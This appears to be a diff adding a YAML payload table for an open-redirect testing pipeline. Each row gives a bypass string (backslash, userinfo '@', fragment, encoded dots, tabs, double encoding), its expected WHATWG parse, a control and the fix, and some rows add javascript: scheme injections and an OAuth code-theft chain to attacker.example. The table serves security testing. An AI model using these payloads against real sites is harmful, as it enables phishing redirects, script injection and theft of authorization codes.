@@ -1,0 +1,126 @@
+# Open-redirect bypass families, measured against the WHATWG parser (recipe open_redirect, stage `ladder`).
+#
+# Every row states what the BROWSER resolves the value to when it is parsed
+# against a same-origin base. That resolution decides whether the row can ever
+# be a finding: a value that resolves back to the target host is not an open
+# redirect no matter how suspicious the string looks in a proxy log.
+#
+# Checked 2026-11-27.
+table: payloads/redirect_bypass_families
+class: open_redirect
+kind: ladder
+checked: "2026-11-27"
+note: >-
+  The corpus's costliest false positive is a value that resolves on-origin.
+  "https:evil.example" against base https://good.example/ resolves to
+  https://good.example/evil.example - same host, same origin, NOT an open
+  redirect. Likewise "https://good.example/@evil.example" and
+  "https://good.example/#@evil.example" stay on good.example. Mark those
+  NOT_A_FINDING and never file them; the proof for any other row is an
+  off-origin host in the parsed result, not a string that contains the word evil.
+source: "https://url.spec.whatwg.org/#concept-basic-url-parser (special schemes, backslash, userinfo, percent-decode); https://url.spec.whatwg.org/#host-parsing; RFC 3986 s4.2; RFC 9700 s4.1.3"
+rows:
+  - id: scheme-relative
+    when: "validator == any"
+    do: "//evil.example and ///evil.example"
+    oracle: "Location: //evil.example with a 3xx, and the browser resolves it to https://evil.example/ (off-origin)"
+    control: "/path resolves to the target host and stays on-origin, proving the parameter is used and the difference is the leading //"
+    proves: "network-path reference; only a finding when the Location really is emitted with two slashes"
+    source: "RFC 3986 s4.2 (network-path reference); https://url.spec.whatwg.org/"
+    checked: "2026-11-27"
+  - id: backslash-special-scheme
+    when: "validator == any"
+    do: "/\\evil.example and https://good.example\\@evil.example"
+    oracle: "the parsed host is evil.example (backslash is a path separator in special schemes), so a redirect lands off-origin"
+    control: "%5C inside a path segment returns 404 with no redirect, proving an encoded backslash is not the same input"
+    proves: "the WHATWG parser treats \\ as / for http(s); a validator that only looks for // misses it"
+    source: "https://url.spec.whatwg.org/#concept-basic-url-parser (invalid-reverse-solidus state)"
+    checked: "2026-11-27"
+  - id: userinfo-at
+    when: "validator == any"
+    do: "https://evil.example\\@good.example and https://good.example@evil.example and http://evil.example:80\\@good.example"
+    oracle: "the parsed host is evil.example in all three, so an allowlist that greps for good.example passes a value that leaves the site"
+    control: "https://good.example/@evil.example parses to host good.example (the @ is in the path) and stays on-origin"
+    proves: "everything before the last @ is userinfo; compare hostname after parsing, never the raw string"
+    source: "https://url.spec.whatwg.org/#authority-state"
+    checked: "2026-11-27"
+  - id: fragment-smuggling
+    when: "validator == any"
+    do: "https://evil.example#@good.example and https://evil.example#good.example"
+    oracle: "the parsed host is evil.example; the #... part is a fragment and never sent to any server"
+    control: "https://good.example/#@evil.example parses to host good.example and stays on-origin"
+    proves: "an endsWith('@good.example') or includes('good.example') check on the full URL is defeated by a fragment"
+    source: "https://url.spec.whatwg.org/ (fragment); RFC 3986 s3.5"
+    checked: "2026-11-27"
+  - id: suffix-subdomain-match
+    when: "validator == substring_or_endsWith"
+    do: "https://good.example.evil.example and https://evil-good.example and https://good.example.attacker.example"
+    oracle: "Location goes off-origin because the host is good.example.evil.example / evil-good.example"
+    control: "https://sub.good.example is the only suffix form that stays on-origin - it requires the dot boundary"
+    proves: "the fix is host === good.example or host.endsWith('.good.example'), with the dot"
+    source: "https://url.spec.whatwg.org/#host-parsing; https://cheatsheetseries.owasp.org/cheatsheets/Unvalidated_Redirects_and_Forwards_Cheat_Sheet.html"
+    checked: "2026-11-27"
+  - id: percent-encoded-dot
+    when: "validator == regex_on_raw_value"
+    do: "https://good.example%2eevil.example and https://good.example%E3%80%82evil.example (ideographic full stop)"
+    oracle: "both normalize to host good.example.evil.example, so a redirect lands off-origin"
+    control: "https://good.example/a%2eb returns 200 on the same host with %2e kept in the path, proving %2e in a path is not a host separator"
+    proves: "decode, then parse, then compare; a regex on the raw value cannot see the normalization"
+    source: "https://url.spec.whatwg.org/#host-parsing (percent-decode then IDNA); https://www.unicode.org/reports/tr46/"
+    checked: "2026-11-27"
+  - id: tab-and-newline-in-host
+    when: "validator == any"
+    do: "https://good.example%09.evil.example and a literal tab inside the host of the parameter value"
+    oracle: "the tab is stripped during parsing, host becomes good.example.evil.example, redirect lands off-origin"
+    control: "a tab inside a path segment is percent-encoded and the host is unchanged"
+    proves: "tab/CR/LF are removed before host parsing; a validator that compares pre-parse bytes sees a different host"
+    source: "https://url.spec.whatwg.org/#concept-basic-url-parser (ASCII tab or newline removal)"
+    checked: "2026-11-27"
+  - id: javascript-scheme
+    when: "validator == host_allowlist_only"
+    do: "javascript:window.__metis_xss=1 and JaVaScRiPt:window.__metis_xss=1 and &#106;avascript:window.__metis_xss=1 through an HTML sink"
+    oracle: "clicking the link sets window.__metis_xss === 1 in the target origin, or the Location header carries the javascript: URL"
+    control: "the server rejecting non-http(s) returns 400 and no Location, proving a scheme allowlist exists"
+    proves: "scheme must be allow-listed after parsing; a host allowlist check alone never sees this"
+    source: "https://url.spec.whatwg.org/ (scheme parsing); CWE-601"
+    checked: "2026-11-27"
+  - id: on-origin-relative-confusion
+    when: "any"
+    do: "https:evil.example against base https://good.example/"
+    oracle: "parsed result is https://good.example/evil.example - SAME host, SAME origin"
+    control: "no control needed: this row exists to be identified and discarded"
+    proves: "NOT_A_FINDING - do not file. The string looks like a scheme bypass but the parser treats evil.example as a path"
+    source: "https://url.spec.whatwg.org/#concept-basic-url-parser (special scheme with one slash stays relative)"
+    checked: "2026-11-27"
+  - id: on-origin-path-at
+    when: "any"
+    do: "https://good.example/@evil.example and https://good.example/#@evil.example"
+    oracle: "parsed host is good.example; the value lands on the target origin"
+    control: "no control needed: the row exists to be identified and discarded"
+    proves: "NOT_A_FINDING - do not file. These are the allowlist's positive controls, not bypasses"
+    source: "https://url.spec.whatwg.org/#authority-state"
+    checked: "2026-11-27"
+  - id: htm-vertical-tab-scheme-smuggle
+    when: "validator == scheme_regex"
+    do: "java%09script:window.__metis_xss=1 and java%0dscript: and %01javascript:"
+    oracle: "the browser strips the control character and the resulting scheme is javascript:, executing on click"
+    control: "the same value with a safe path (https%09://good.example/) stays https and resolves on-origin, proving the strip happens"
+    proves: "control characters inside a scheme are dropped by the URL parser; a regex for '^javascript:' misses them"
+    source: "https://url.spec.whatwg.org/#concept-basic-url-parser (tab/newline removal before scheme parse)"
+    checked: "2026-11-27"
+  - id: oauth-code-ride
+    when: "protocol == oauth2"
+    do: "redirect_uri=https://client.example/cb?redirect_to=https://attacker.example/cb on a client whose registered URI is https://client.example/cb?*"
+    oracle: "302 chain ending at attacker.example with code= in the final URL; the code rides the Location header, not a fragment"
+    control: "the byte-identical registered redirect_uri yields 302 to /cb with code= and stops on client.example"
+    proves: "the redirect_uri wildcard plus an open redirector on the client = code theft; the impact row for this ladder"
+    source: "https://www.rfc-editor.org/rfc/rfc9700.html s2.1, s4.1.3, s4.11"
+    checked: "2026-11-27"
+  - id: double-encoded-slash-in-hostposition
+    when: "validator == decode_once"
+    do: "%2f%2fevil.example and %252f%252fevil.example in the redirect parameter"
+    oracle: "the tier that decodes last turns it into //evil.example and the emitted Location is off-origin"
+    control: "the single-encoded form is rejected while the double-encoded one redirects, which localizes which tier decodes"
+    proves: "the redirect target is decoded by one tier and validated by another"
+    source: "RFC 3986 s2.1 (percent-encoding); https://url.spec.whatwg.org/"
+    checked: "2026-11-27"
